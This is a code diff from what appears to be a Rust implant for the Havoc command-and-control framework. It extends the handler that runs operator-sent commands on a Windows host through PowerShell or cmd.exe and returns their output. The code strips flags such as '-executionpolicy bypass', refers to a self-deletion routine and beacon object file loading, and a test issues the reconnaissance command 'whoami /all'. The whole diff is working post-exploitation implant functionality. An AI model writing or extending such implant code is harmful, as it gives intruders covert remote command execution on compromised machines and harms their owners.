@@ -197,32 +197,111 @@ fn handle_proc_create(subcmd_raw: u32, rest: &[u8]) -> DispatchResult {
     ])
 }
 
+/// 解析 Windows 侧原生 Shell 调用方式。
+///
+/// 区分 `cmd.exe` 与 `powershell.exe` / `pwsh.exe`，避免 PowerShell 脚本被额外套一层 `cmd.exe /c`
+/// 导致引号/管道/美元符被二次转义。
+#[derive(Debug, Clone, PartialEq, Eq)]
+enum WindowsShellInvocation {
+    /// 走 `cmd.exe /c <script>`。
+    Cmd(String),
+    /// 直调 `powershell.exe` / `pwsh.exe -NoProfile -NonInteractive -Command <script>`。
+    PowerShell {
+        /// 可执行文件路径或命令名（如 `powershell.exe` 或 `pwsh.exe`）。
+        executable: String,
+        /// 剥除重复 `-NoProfile`/`-NonInteractive`/`-Command` 前缀后的脚本文本。
+        script: String,
+    },
+}
+
+/// 判断目标路径是否指向 PowerShell（`powershell.exe` / `pwsh.exe`）。
+fn is_powershell_path(path: &str) -> bool {
+    let lower = path.trim().to_ascii_lowercase();
+    lower == "powershell"
+        || lower == "powershell.exe"
+        || lower.ends_with("\\powershell.exe")
+        || lower.ends_with("/powershell.exe")
+        || lower == "pwsh"
+        || lower == "pwsh.exe"
+        || lower.ends_with("\\pwsh.exe")
+        || lower.ends_with("/pwsh.exe")
+}
+
+/// 剥除已由服务端预拼好的 `-NoProfile -NonInteractive -Command` 前缀，避免重复叠加参数。
+fn strip_powershell_prefix(args: &str) -> String {
+    let mut rest = args.trim_start();
+    loop {
+        let lower = rest.to_ascii_lowercase();
+        if let Some(after) = lower
+            .strip_prefix("-noprofile")
+            .or_else(|| lower.strip_prefix("-nop"))
+            .or_else(|| lower.strip_prefix("-noninteractive"))
+            .or_else(|| lower.strip_prefix("-noni"))
+            .or_else(|| lower.strip_prefix("-executionpolicy bypass"))
+        {
+            let consumed = rest.len() - after.len();
+            if rest.as_bytes().get(consumed).is_none_or(|b| b.is_ascii_whitespace()) {
+                rest = rest[consumed..].trim_start();
+                continue;
+            }
+        }
+        for flag in ["-command ", "-c "] {
+            if lower.starts_with(flag) {
+                return rest[flag.len()..].trim_start().to_string();
+            }
+        }
+        return rest.to_string();
+    }
+}
+
+/// 将 `CommandProc::Create` 的 `(process_path, process_args)` 归一成 Windows 原生 Shell 调用方案。
+fn resolve_windows_shell(process_path: &str, process_args: &str) -> WindowsShellInvocation {
+    if is_powershell_path(process_path) {
+        return WindowsShellInvocation::PowerShell {
+            executable: process_path.trim().to_string(),
+            script: strip_powershell_prefix(process_args),
+        };
+    }
+    WindowsShellInvocation::Cmd(translate_to_shell_cmd(process_path, process_args))
+}
+
 /// Execute a shell command via the platform-native shell and return
 /// `(success, child_pid, captured_output)`.
 ///
-/// On **Windows** the command is dispatched through `cmd.exe /c <shell_cmd>`,
-/// matching the wire format sent by the Havoc operator console.
+/// On **Windows**:
+/// - `powershell.exe` / `pwsh.exe` is launched directly with `-NoProfile -NonInteractive -Command`.
+/// - All other shell invocations run through `cmd.exe /c <shell_cmd>`.
 ///
 /// On **Unix** (Linux / macOS — used in CI and cross-compile test builds) the
 /// command is translated from the Windows `cmd.exe /c` style and run via
 /// `/bin/sh -c`.
 #[cfg(windows)]
 fn spawn_shell_command(process_path: &str, process_args: &str) -> (bool, u32, Vec<u8>, i32) {
-    // Extract the bare shell command from the `/c <cmd>` style the Havoc client sends.
-    let shell_cmd = translate_to_shell_cmd(process_path, process_args);
-    info!(shell_cmd = %shell_cmd, "running via cmd.exe /c");
-    // 必须用 raw_arg：`Command::arg` 会按 CreateProcess 规则把命令里的引号
-    // 转义成 `\"`；cmd.exe 不认反斜杠转义，会把 `reg query "HKLM\..."` 里的引号
-    // 当成普通字符，最终传给 reg.exe 的项名多出一个前导反斜杠，实测报
-    // “系统找不到指定的注册表项或值”。raw_arg 把整段命令行原样交给 cmd.exe，
-    // 行为与手工在 cmd 里执行一致（与 uninstall.rs 的自删除实现同一处理）。
-    match SysCommand::new("cmd.exe")
-        .raw_arg("/c")
-        .raw_arg(&shell_cmd)
-        .stdout(Stdio::piped())
-        .stderr(Stdio::piped())
-        .spawn()
-    {
+    let child_result = match resolve_windows_shell(process_path, process_args) {
+        WindowsShellInvocation::PowerShell { executable, script } => {
+            info!(executable = %executable, script = %script, "running natively via PowerShell");
+            SysCommand::new(&executable)
+                .args(["-NoProfile", "-NonInteractive", "-Command", &script])
+                .stdout(Stdio::piped())
+                .stderr(Stdio::piped())
+                .spawn()
+        }
+        WindowsShellInvocation::Cmd(shell_cmd) => {
+            info!(shell_cmd = %shell_cmd, "running via cmd.exe /c");
+            // 必须用 raw_arg：`Command::arg` 会按 CreateProcess 规则把命令里的引号
+            // 转义成 `\"`；cmd.exe 不认反斜杠转义，会把 `reg query "HKLM\..."` 里的引号
+            // 当成普通字符，最终传给 reg.exe 的项名多出一个前导反斜杠，实测报
+            // “系统找不到指定的注册表项或值”。raw_arg 把整段命令行原样交给 cmd.exe，
+            // 行为与手工在 cmd 里执行一致（与 uninstall.rs 的自删除实现同一处理）。
+            SysCommand::new("cmd.exe")
+                .raw_arg("/c")
+                .raw_arg(&shell_cmd)
+                .stdout(Stdio::piped())
+                .stderr(Stdio::piped())
+                .spawn()
+        }
+    };
+    match child_result {
         Ok(child) => {
             let child_pid = child.id();
             match child.wait_with_output() {
@@ -244,7 +323,7 @@ fn spawn_shell_command(process_path: &str, process_args: &str) -> (bool, u32, Ve
             }
         }
         Err(e) => {
-            warn!("ProcCreate: cmd.exe spawn failed: {e}");
+            warn!("ProcCreate: shell spawn failed: {e}");
             (false, 0u32, format!("error: {e}").into_bytes(), -1)
         }
     }
@@ -886,5 +965,30 @@ mod proc_bof_tests {
         let sections = u16::from_le_bytes([PROC_BOF_OBJECT[2], PROC_BOF_OBJECT[3]]);
         assert_eq!(machine, 0x8664, "BOF 必须是 x86-64 COFF");
         assert!(sections > 0, "BOF 至少要有一个节");
+    }
+
+    #[test]
+    fn resolve_windows_shell_dispatches_powershell_natively() {
+        assert_eq!(
+            super::resolve_windows_shell(
+                r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+                "-NoProfile -NonInteractive -Command Get-Process | Select-Object -First 3",
+            ),
+            super::WindowsShellInvocation::PowerShell {
+                executable: r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe".into(),
+                script: "Get-Process | Select-Object -First 3".into(),
+            }
+        );
+        assert_eq!(
+            super::resolve_windows_shell("pwsh.exe", "$PSVersionTable.PSVersion"),
+            super::WindowsShellInvocation::PowerShell {
+                executable: "pwsh.exe".into(),
+                script: "$PSVersionTable.PSVersion".into(),
+            }
+        );
+        assert_eq!(
+            super::resolve_windows_shell(r"C:\Windows\System32\cmd.exe", "/c whoami /all"),
+            super::WindowsShellInvocation::Cmd("whoami /all".into()),
+        );
     }
 }
